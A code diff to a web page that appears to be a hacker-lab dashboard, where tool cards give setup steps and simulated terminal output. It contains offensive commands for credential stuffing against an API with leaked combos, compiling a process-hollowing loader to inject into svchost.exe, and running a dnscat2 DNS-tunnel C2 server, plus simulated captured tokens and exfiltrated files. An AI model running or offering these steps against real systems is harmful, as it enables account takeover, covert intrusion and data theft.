+          { type: 'success', text: '[CAPTURED] Refresh_Token: eyJhbGciOiJSUzI1NiIs... [VALID TOKEN]' }
         ]
       },
       {
@@ -1255,9 +1569,15 @@
         category: 'ADVERSARY',
         badge: 'LAB // 13',
         desc: 'Asynchronous HTTP credential stuffing engine supporting distributed proxy rotation and validation.',
-        installCmd: 'pip install aiohttp requests colorama && git clone https://github.com/dx08/cred-stuffer.git',
-        installNotes: 'Requires Python 3.10+ and a rotating SOCKS5/HTTP proxy list.',
         defaultCmd: 'dx08-stuffer --combos leak.txt --target https://api.target.com/v1/auth -t 100',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'SETUP PYTHON ASYNC ENVIRONMENT',
+            desc: 'Install required async modules (aiohttp, requests, colorama).',
+            code: 'pip install aiohttp requests colorama\npython3 stuffer.py -h'
+          }
+        ],
         commands: [
           {
             title: 'Async Multi-Target Combo Attack',
@@ -1266,8 +1586,8 @@
           }
         ],
         simOutput: [
-          '[PROGRESS] Tested: 1,420 | Hits: 28 | Bad: 1,392',
-          '[SUCCESS HIT] user: dev_ops@company.com | pass: Tokyo2024! | ENTERPRISE'
+          { type: 'dim', text: '[PROGRESS] Tested: 1,420 | Hits: 28 | Bad: 1,392' },
+          { type: 'success', text: '[SUCCESS HIT] user: dev_ops@company.com | pass: Tokyo2024! | ENTERPRISE' }
         ]
       },
       {
@@ -1276,9 +1596,15 @@
         category: 'ADVERSARY',
         badge: 'LAB // 14',
         desc: 'Memory injection and evasion simulator demonstrating PE injection into suspended trusted processes.',
-        installCmd: 'sudo apt install mingw-w64 gcc make -y',
-        installNotes: 'Compiles native Windows C/C++ memory loaders and shellcode inject runners.',
         defaultCmd: 'dx08-hollow --target svchost.exe --payload beacon.bin',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'COMPILE INJECTION LOADER',
+            desc: 'Use MinGW x86_64 compiler on Kali to build the PE injector binary.',
+            code: 'x86_64-w64-mingw32-gcc -o loader.exe hollowing.c -lntdll'
+          }
+        ],
         commands: [
           {
             title: 'Inject Shellcode into Suspended svchost.exe',
@@ -1287,10 +1613,10 @@
           }
         ],
         simOutput: [
-          '[+] Target spawned in SUSPENDED state (PID: 4982)',
-          '[+] NtUnmapViewOfSection unmapped original code section',
-          '[+] VirtualAllocEx allocated RWX memory at image base',
-          '[+] ResumeThread executed -> Process running covertly.'
+          { type: 'dim', text: '[+] Target spawned in SUSPENDED state (PID: 4982)' },
+          { type: 'dim', text: '[+] NtUnmapViewOfSection unmapped original code section' },
+          { type: 'dim', text: '[+] VirtualAllocEx allocated RWX memory at image base' },
+          { type: 'success', text: '[+] ResumeThread executed -> Process running covertly.' }
         ]
       },
       {
@@ -1299,9 +1625,15 @@
         category: 'ADVERSARY',
         badge: 'LAB // 15',
         desc: 'Covert command and control channel encapsulating data exfiltration inside DNS TXT and A records.',
-        installCmd: 'sudo apt install iodine -y || git clone https://github.com/iagox86/dnscat2.git',
-        installNotes: 'Runs authoritative DNS server on port 53 for outbound exfiltration.',
         defaultCmd: 'dx08-tunnel -domain ns1.c2-zone.com -secret DX08KEY',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'SETUP DNSCAT2 SERVER',
+            desc: 'Clone dnscat2 repository and run the authoritative DNS server listener on UDP port 53.',
+            code: 'git clone https://github.com/iagox86/dnscat2.git && cd dnscat2/server && bundle install'
+          }
+        ],
         commands: [
           {
             title: 'Start Authoritative DNS Listener',
@@ -1310,9 +1642,9 @@
           }
         ],
         simOutput: [
-          '[DNS-C2] Server listening on UDP port 53',
-          '[*] Incoming query: 4d616c6963696f7573.tunnel.darkxcyberxz.net',
-          '[COMPLETE] Reconstructed file: sensitive.pdf (2.4 MB) written to /blackbox/'
+          { type: 'dim', text: '[DNS-C2] Server listening on UDP port 53' },
+          { type: 'warn', text: '[*] Incoming query: 4d616c6963696f7573.tunnel.darkxcyberxz.net' },
+          { type: 'success', text: '[COMPLETE] Reconstructed file: sensitive.pdf (2.4 MB) written to /blackbox/' }
         ]
       },
       {
@@ -1321,9 +1653,15 @@
         category: 'RECON',
         badge: 'LAB // 16',
         desc: 'Autonomous machine learning threat modeling engine predicting attack paths and perimeter blast radius.',
-        installCmd: 'pip install torch transformers scikit-learn numpy pandas',
-        installNotes: 'Pre-trained weights require CUDA-capable GPU with 8GB+ VRAM.',
         defaultCmd: 'dx08-ai --model threat-recon-v4 --target darkxcyberxz-perimeter',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'INITIALIZE NEURAL TENSOR ENVIRONMENT',
+            desc: 'Load PyTorch and pre-trained weights for attack surface correlation.',
+            code: 'pip install torch transformers scikit-learn\npython3 threat_model.py --init'
+          }
+        ],
         commands: [
           {
             title: 'Neural Attack Surface Correlation',
@@ -1332,9 +1670,9 @@
           }
         ],
         simOutput: [
-          '[NEURAL-CORE] Loading Threat Matrix Weights v4.2.0...',
-          '[PREDICTION] Critical Attack Path: Phishing -> Token Replay -> SMB Lateral Movement',
-          '[RISK SCORE] Critical Exposure Index: 89.4 / 100'
+          { type: 'dim', text: '[NEURAL-CORE] Loading Threat Matrix Weights v4.2.0...' },
+          { type: 'warn', text: '[PREDICTION] Critical Attack Path: Phishing -> Token Replay -> SMB Lateral Movement' },
+          { type: 'success', text: '[RISK SCORE] Critical Exposure Index: 89.4 / 100' }
         ]
       }
     ];
@@ -1398,21 +1736,49 @@
       // Header Meta
       document.getElementById('activeToolName').innerHTML = `<span class="accent">//</span> ${tool.name}`;
       document.getElementById('activeToolMeta').innerText = `CATEGORY: ${tool.category} // ${tool.badge} // STATUS: ACTIVE IN MEMORY`;
-      document.getElementById('activeTerminalTag').innerText = `${tool.name} // CLI SIMULATOR`;
+      document.getElementById('terminalTitleBar').innerText = `kali@darkxcyberxz:~ (${tool.id}.sh)`;
       document.getElementById('cliCommandInput').value = tool.defaultCmd;
 
-      // Linux Installation Section
-      document.getElementById('installDesc').innerText = tool.installNotes || 'Install the package and all required runtime dependencies using the native Linux package manager.';
-      document.getElementById('installCommandText').innerText = tool.installCmd;
+      // Render Step-by-Step Workflow & Menus
+      renderWorkflowSteps(tool);
 
       // Render Dynamic Cheatsheet
       renderCommands(tool);
 
-      // Reset Terminal
+      // Reset Kali Terminal Simulation
       clearTerminal();
-      printTermLine(`[DX08] Initialized Blacksite Operational Module: ${tool.name}`, 'term-success');
-      printTermLine(`[INFO] Run predefined scripts below or enter custom command in prompt.`, 'term-dim');
-      printTermLine(`dx08@blacksite:~# ${tool.defaultCmd}`, 'term-cmd');
+      printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
+      printTermLine(`└─$ ${tool.defaultCmd}`, 'term-cmd');
+      printTermLine(`[INITIALIZING] Spawning ${tool.name} interactive session...`, 'term-dim');
+      
+      // Auto run simulation preview
+      setTimeout(() => {
+        streamToolOutput(tool.simOutput);
+      }, 300);
+    }
+
+    function renderWorkflowSteps(tool) {
+      const container = document.getElementById('workflowTimeline');
+      container.innerHTML = '';
+
+      tool.steps.forEach(s => {
+        const card = document.createElement('div');
+        card.className = 'workflow-step-card';
+        card.innerHTML = `
+          <div class="step-card-top">
+            <div class="step-badge-title">
+              <span class="step-number">STEP ${s.stepNum}</span>
+              <span class="step-title">${s.title}</span>
+            </div>
+            <button class="btn-step-copy" onclick="copyToClipboard('${escapeQuotes(s.code)}')">COPY STEP</button>
+          </div>
+          <div class="step-details-text">${s.desc}</div>
+          <div class="code-preview-block">
+            <pre>${escapeHtml(s.code)}</pre>
+          </div>
+        `;
+        container.appendChild(card);
+      });
     }
 
     function renderCommands(tool) {
@@ -1435,12 +1801,6 @@
         `;
         grid.appendChild(box);
       });
-    }
-
-    function copyInstallCmd() {
-      playBeep(1200, 0.04);
-      const cmd = document.getElementById('installCommandText').innerText;
-      copyToClipboard(cmd);
     }
 
     function escapeQuotes(str) {
@@ -1472,28 +1832,36 @@
     function runSpecificCommand(cmd) {
       playBeep(850, 0.07);
       document.getElementById('cliCommandInput').value = cmd;
-      printTermLine(`dx08@blacksite:~# ${cmd}`, 'term-cmd');
-      printTermLine(`[EXECUTING] Initializing blacksite runtime sandbox...`, 'term-dim');
-      
-      let delay = 320;
-      currentTool.simOutput.forEach((line) => {
+      printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
+      printTermLine(`└─$ ${cmd}`, 'term-cmd');
+      printTermLine(`[EXECUTING] Process running in isolated Kali Linux sandbox...`, 'term-dim');
+
+      setTimeout(() => {
+        streamToolOutput(currentTool.simOutput);
+      }, 250);
+    }
+
+    function streamToolOutput(lines) {
+      let delay = 100;
+      lines.forEach((item) => {
         setTimeout(() => {
-          let style = '';
-          if (line.includes('open') || line.includes('Cracked') || line.includes('SUCCESS') || line.includes('vulnerable')) {
-            style = 'term-success';
-          } else if (line.includes('WARNING') || line.includes('[!]')) {
-            style = 'term-warn';
-          } else if (line.includes('ERROR') || line.includes('Denied')) {
-            style = 'term-err';
-          }
-          printTermLine(line, style);
+          let styleClass = 'term-dim';
+          if (item.type === 'banner') styleClass = 'term-banner';
+          else if (item.type === 'menu') styleClass = 'term-menu-header';
+          else if (item.type === 'cmd') styleClass = 'term-cmd';
+          else if (item.type === 'success') styleClass = 'term-success';
+          else if (item.type === 'warn') styleClass = 'term-warn';
+          else if (item.type === 'err') styleClass = 'term-err';
+
+          printTermLine(item.text, styleClass);
         }, delay);
-        delay += 160;
+        delay += 140;
       });
 
       setTimeout(() => {
-        printTermLine(`[OPERATION COMPLETED] Process returned 0 (SUCCESS)`, 'term-success');
-      }, delay + 80);
+        printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
+        printTermLine(`└─$ █`, 'term-cmd');
+      }, delay + 100);
     }
 
     function printTermLine(text, styleClass = '') {
@@ -1520,7 +1888,7 @@
     function copyToClipboard(text) {
       playBeep(1200, 0.04);
       navigator.clipboard.writeText(text).then(() => {
-        printTermLine(`[CLIPBOARD] Copied to buffer: ${text}`, 'term-warn');
+        printTermLine(`[CLIPBOARD] Copied to buffer: ${text.split('\n')[0]}...`, 'term-warn');
       }).catch(() => {
         printTermLine(`[ERROR] Failed to access clipboard`, 'term-err');
       });
